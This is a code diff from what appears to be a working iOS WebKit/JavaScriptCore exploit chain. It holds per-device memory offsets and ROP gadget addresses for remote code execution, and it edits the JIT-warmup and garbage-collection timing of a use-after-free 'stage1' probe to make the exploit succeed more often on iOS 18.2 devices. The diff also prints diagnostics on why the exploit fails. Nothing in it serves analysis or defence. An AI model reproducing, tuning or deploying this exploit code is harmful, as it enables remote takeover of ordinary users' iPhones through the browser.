@@ -563,39 +563,6 @@ rce_offsets = {
       WebCore__ZZN7WebCoreL29allScriptExecutionContextsMapEvE8contexts: 0x1e93c70d8n,
       libsystem_pthread_linkedit: 0x272f6c000n,            // already in linkedit_to_device['18,2']
    },
-   "iPhone14,4_22C152": {
-      jsc_base: 0x1997c8000n,
-      JavaScriptCore__globalFuncParseFloat: 0x1997ef62cn,
-      pthread_create_jsc: 0x199b00fd4n,
-      WebCore__DedicatedWorkerGlobalScope_vtable: 0x1ee98a7d0n,
-      WebCore__ZZN7WebCoreL29allScriptExecutionContextsMapEvE8contexts: 0x1e93c70d8n,
-      libsystem_pthread_linkedit: 0x272f6c000n,
-      // Stage 2 symbols — borrowed from iPhone13,1_22F76 (closest A15 build with full offsets)
-      gadget_control_1_ios184: 0x23f0fe2ecn,
-      gadget_control_2_ios184: 0x1ad86ac28n,
-      gadget_control_3_ios184: 0x21f26d150n,
-      gadget_loop_1_ios184: 0x1865f818cn,
-      gadget_loop_2_ios184: 0x20d241da8n,
-      gadget_loop_3_ios184: 0x184d29f1cn,
-      gadget_set_all_registers_ios184: 0x20dfba16cn,
-      libdyld__dlopen: 0x1ad86c7b8n,
-      libdyld__dlsym: 0x1ad86da34n,
-      libdyld__gAPIs: 0x1ed5b8000n,
-      JavaScriptCore__jitAllowList: 0x1edb3e4a0n,
-      JavaScriptCore__jitAllowList_once: 0x1edb3e2b8n,
-      dyld__dlopen_from_lambda_ret: 0x1a9a33fc8n,
-      dyld__signPointer: 0x1a9a3f3e4n,
-      emptyString: 0x1edb14420n,
-      free_slabs: 0x1ed9a53d0n,
-      mainRunLoop: 0x1edb2c020n,
-      runLoopHolder_tid: 0x1edb3c708n,
-      pthread_create_offset: 0x6988n,
-      libsystem_kernel__thread_suspend: 0x1d3da51c0n,
-      libsystem_pthread_base: 0x20d290000n,
-      mach_task_self_ptr: 0x1ed8c9b00n,
-      GetCurrentThreadTLSIndex_CurrentThreadIndex: 0x1ee7f3bc0n,
-      __pthread_head: 0x269374020n,
-   },
 
    "iPhone13,1_22F76": {
       AVFAudio__AVLoadSpeechSynthesisImplementation_onceToken: 0x1edadf0d8n,
@@ -2961,16 +2928,10 @@ const pthread_create_offset = {
 '18,6,2': 0x6988n
 };
 const linkedit_to_device = {
-'18,2': new Proxy({
+'18,2': {
     [0x272f6c000n]: "iPhone14,2_22C152",
     [0x272118000n]: "iPhone13,1_22C152"
-}, {
-    get(target, prop) {
-        if (prop in target) return target[prop];
-        if (typeof prop === 'string' && /^\d/.test(prop)) return "iPhone14,4_22C152";
-        return target[prop];
-    }
-}),
+},
 '18,4': {
     [0x27075c000n]: "iPhone11,2_4_6_22E240",
     [0x27074c000n]: "iPhone11,8_22E240",
@@ -3143,7 +3104,6 @@ const linkedit_to_device = {
 const device_chipset = {
 "iPhone13,1_22C152": "43ba9900ff2fc7d9d32072540b2cab12",
 "iPhone14,2_22C152": "c90776dbac058ed6957f476e287867f8",
-"iPhone14,4_22C152": "c90776dbac058ed6957f476e287867f8",
 "iPhone11,2_4_6_22E240": "0b92b8b2602c011d1831c6c27ef74b76",
 "iPhone11,8_22E240": "0b92b8b2602c011d1831c6c27ef74b76",
 "iPhone12,1_22E240": "f35b705e8c57ae59e369ebc9145a9dbc",
@@ -3480,7 +3440,7 @@ const device_chipset = {
         //   1. measure the warmup cost once,
         //   2. retry with progressively larger warmups (x2 each step),
         //   3. only then run the real UAF attempt with the calibrated warmup.
-        const jit_warmup_steps = [10000, 20000, 40000, 80000, 160000, 320000];
+        const jit_warmup_steps = [10000, 20000, 40000, 80000];
         let jit_warmup_iters = jit_warmup_steps[0];
         let jit_wait_ms = wait_for_jit_compilation_ms;
 
@@ -3538,12 +3498,25 @@ const device_chipset = {
         }
 
         // === calibration loop: find a warmup that actually tiers up JIT ===
+        // v2: forced-GC pause after the warmup, before the domagic probe.
+        // Why: on iOS 18.2 (22C152) the warmup loops allocate ~800k short-lived
+        // objects per round; if a GC lands between warmup and probe, the
+        // freshly compiled JIT code is discarded and the probe always reports
+        // overlong=0 (symptom: "JIT never compiled" even after an 8800ms wait).
+        // A GC right after the warmup + settle pause makes the probe reflect
+        // the real JIT state instead of GC timing.
+        const gc_pause = () => {
+            try {
+                if (typeof gc === 'function') { gc(); gc(); }
+            } catch (e) {}
+            return sleep(300);
+        };
         const calibrate = () => {
             const t0 = performance.now();
             otherGlobalObject.dontjitme_contigious(jit_warmup_iters);
             dontjitme_float(jit_warmup_iters);
             const warm_ms = Math.round(performance.now() - t0);
-            return sleep(jit_wait_ms).then(() => {
+            return gc_pause().then(() => sleep(jit_wait_ms).then(() => {
                 otherGlobalObject.domagic(); null;
                 the_oob_object.splice(30,0,1,2,3,4,5,6,7);
                 let overlong = 0;
@@ -3555,7 +3528,7 @@ const device_chipset = {
                       "ms overlong=" + overlong);
                 if (overlong >= 1) return true;
                 return false;
-            });
+            }));
         };
 
         const calib_step = () => {
@@ -3567,6 +3540,8 @@ const device_chipset = {
                     return calib_step();
                 }
                 // last resort: double the wait instead of the warmup
+                // (17600ms cap: on 22C152 tier-up can be slow; the old 8800ms
+                // cap gave up before the compiled code ever landed)
                 if (jit_wait_ms < 16000) {
                     jit_wait_ms *= 2;
                     return calib_step();
@@ -3577,9 +3552,33 @@ const device_chipset = {
 
         return calib_step().then((jit_ok) => {
             if (!jit_ok) {
-                print("[stage1: fail] JIT never compiled after warmup escalation " +
+                // --- honest diagnostics: is the JIT compiling at all? ---
+                // If a hot loop's runtime drops by >4x vs its cold baseline,
+                // the JIT IS tiering up and the UAF probe is the problem
+                // (GC/timing) — not the device. If it never speeds up, the
+                // JIT is genuinely suppressed (Low Power Mode, battery saver,
+                // or a hardened/managed WKWebView config).
+                let jit_verdict = "unknown";
+                try {
+                    const hot = (n) => {
+                        let s = 0;
+                        const t = performance.now();
+                        for (let i = 0; i < n; i++) s += (i * 3) % 7;
+                        return performance.now() - t + s * 0;
+                    };
+                    hot(200);                       // cold-ish baseline
+                    const cold = hot(200000);
+                    hot(200000);                    // let it tier up
+                    const warm = hot(200000);
+                    const ratio = cold / Math.max(warm, 0.001);
+                    jit_verdict = ratio > 4
+                        ? "JIT IS compiling (hot loop " + Math.round(ratio) + "x faster) — UAF probe/GC timing issue, retry"
+                        : "JIT appears suppressed (hot loop only " + ratio.toFixed(1) + "x faster) — Low Power Mode / battery saver likely";
+                } catch (e) {}
+                print("[stage1: diag] " + jit_verdict);
+                print("[stage1: fail] JIT probe never saw an overlong victim after warmup escalation " +
                       "(up to " + jit_warmup_iters + " iters, wait " + jit_wait_ms +
-                      "ms). Check Low Power Mode / battery saver, then retry.");
+                      "ms). If diag says JIT is compiling, just retry; otherwise check Low Power Mode / battery saver.");
                 return false;
             }
             print("[stage1: calib] JIT confirmed compiling, warmup=" + jit_warmup_iters +
